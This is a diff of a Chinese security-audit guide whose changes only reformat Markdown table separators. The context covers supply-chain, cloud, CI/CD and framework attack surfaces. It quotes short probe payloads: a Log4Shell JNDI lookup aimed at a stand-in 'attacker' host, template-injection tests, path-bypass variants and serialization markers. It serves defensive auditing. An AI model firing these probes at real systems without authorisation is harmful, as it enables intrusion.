@@ -21,7 +21,7 @@
 **npm/yarn 依赖风险**
 
 | 攻击类型 | 说明 | 典型案例 |
-|----------|------|----------|
+| ---------- | ------ | ---------- |
 | 恶意包 | 名称相似的恶意包(typosquatting) | `crossenv` 窃取环境变量 |
 | 原型污染 | `lodash`/`jQuery` 原型链污染 | CVE-2019-10744 |
 | 依赖劫持 | 维护者账号被接管后植入后门 | `event-stream` 挖矿 |
@@ -73,7 +73,7 @@ mvn dependency:tree
 **常见高危组件漏洞速查**
 
 | 组件 | CVE | 影响 | 检测 |
-| ------|-----|------|------|
+| ------ | ----- | ------ | ------ |
 | Log4j2 | CVE-2021-44228 | RCE | `${jndi:ldap://attacker/}` |
 | Spring4Shell | CVE-2022-22965 | RCE | Spring Framework < 5.3.18 |
 | FastJSON | CVE-2022-25845 | RCE | autoType反序列化 |
@@ -107,7 +107,7 @@ docker history --no-trunc <image>
 ### 1.5 SCA工具推荐
 
 | 工具 | 语言/场景 | 特点 |
-| ------|-----------|------|
+| ------ | ----------- | ------ |
 | `npm audit` / `yarn audit` | JavaScript | 内置,免费 |
 | `pip-audit` / `safety` | Python | 免费 |
 | OWASP Dependency-Check | Java/.NET | 开源,支持多语言 |
@@ -165,7 +165,7 @@ nmap -sV -p- <target>
 ```
 
 | 检查项 | 安全配置 | 风险 |
-| --------|----------|------|
+| -------- | ---------- | ------ |
 | SSH | 禁用root登录、密钥认证、非22端口 | 暴力破解 |
 | 数据库端口 | 仅绑定127.0.0.1/内网IP | 未授权访问 |
 | Redis | 设置密码、禁用外网、rename危险命令 | RCE(写webshell/crontab/ssh) |
@@ -204,7 +204,7 @@ sslyze <target>
 **常见问题**
 
 | 问题 | 风险 | 修复 |
-| ------|------|------|
+| ------ | ------ | ------ |
 | TLS 1.0/1.1 未禁用 | BEAST/POODLE攻击 | 仅启用TLS 1.2+ |
 | 弱密码套件(RC4/DES/MD5) | 降级攻击 | 使用AES-GCM/ChaCha20 |
 | 证书过期/自签名 | 中间人攻击 | 使用Let's Encrypt/CA证书 |
@@ -241,7 +241,7 @@ server {
 **通用云风险 (AWS/Azure/GCP/阿里云)**
 
 | 风险 | 检测方法 | 影响 |
-| ------|----------|------|
+| ------ | ---------- | ------ |
 | S3/OSS桶公开 | `aws s3 ls s3://bucket --no-sign-request` | 数据泄露 |
 | IAM权限过宽 | 检查`*`通配符策略 | 权限提升 |
 | 安全组全开 | 检查`0.0.0.0/0`入站规则 | 暴露内部服务 |
@@ -252,7 +252,7 @@ server {
 **PaaS平台风险 (Railway/Vercel/Heroku/Netlify)**
 
 | 风险 | 说明 | 检测 |
-|------|------|------|
+| ------ | ------ | ------ |
 | 环境变量泄露 | 构建日志/错误页面暴露ENV | 查看公开构建日志 |
 | 域名接管 | CNAME指向已删除的PaaS应用 | `dig CNAME <domain>` 检查悬挂记录 |
 | 共享运行时逃逸 | 多租户容器间隔离不足 | 探测同节点服务 |
@@ -313,7 +313,7 @@ kubectl get networkpolicy -A
 ### 2.6 CI/CD流水线安全
 
 | 风险 | 说明 | 防御 |
-|------|------|------|
+| ------ | ------ | ------ |
 | 密钥明文存储 | Pipeline配置中硬编码密钥 | 使用Vault/Sealed Secrets |
 | 依赖不可信 | CI中拉取未验证的构建工具 | 锁定CI镜像版本 |
 | 构建注入 | PR中修改CI配置执行恶意代码 | Fork PR需审批后才能触发CI |
@@ -353,6 +353,7 @@ kubectl get networkpolicy -A
 - [ ] 网络策略隔离Pod间通信
 
 **CI/CD**
+
 - [ ] 密钥通过Secret管理,不在配置文件中
 - [ ] SCA扫描集成到构建流水线
 - [ ] 制品签名验证
@@ -369,7 +370,7 @@ kubectl get networkpolicy -A
 **自动化指纹采集**
 
 | 指纹来源 | 检测方法 | 信息提取 |
-| ----------|----------|----------|
+| ---------- | ---------- | ---------- |
 | HTTP响应头 | 检查`X-Powered-By`、`Server`、`X-Framework` | 框架名称和版本 |
 | Cookie名称 | `JSESSIONID`(Java), `laravel_session`(Laravel), `_next`(Next.js) | 框架类型 |
 | 默认错误页面 | 触发404/500，分析页面特征、样式、文案 | 框架+调试模式 |
@@ -392,7 +393,7 @@ kubectl get networkpolicy -A
 **CVE数据源**
 
 | 数据源 | URL | 特点 |
-| --------|-----|------|
+| -------- | ----- | ------ |
 | NVD | nvd.nist.gov | 官方CVE库，CVSS评分 |
 | GitHub Advisory | github.com/advisories | 开源项目漏洞，含PoC链接 |
 | Snyk | snyk.io/vuln | 依赖级精确匹配 |
@@ -421,7 +422,7 @@ kubectl get networkpolicy -A
 ### 3.3 常见框架攻击面分类
 
 | 攻击面类型 | 通用检测方法 | 典型漏洞模式 |
-| -----------|-------------|-------------|
+| ----------- | ------------- | ------------- |
 | **路由/中间件绕过** | 路径规范化测试: `//path`、`/./path`、`/%2e/path`、大小写变体、特殊请求头伪造 | 认证绕过、鉴权跳过 |
 | **模板/渲染注入** | 在参数中注入模板语法: `{{7*7}}`(Jinja2), `${7*7}`(Thymeleaf), `<%= 7*7 %>`(ERB) | SSTI→RCE |
 | **反序列化** | 识别序列化格式(`ac ed 00 05`/`O:`/`rO0AB`), 发送恶意序列化数据 | Java/PHP/Python反序列化RCE |
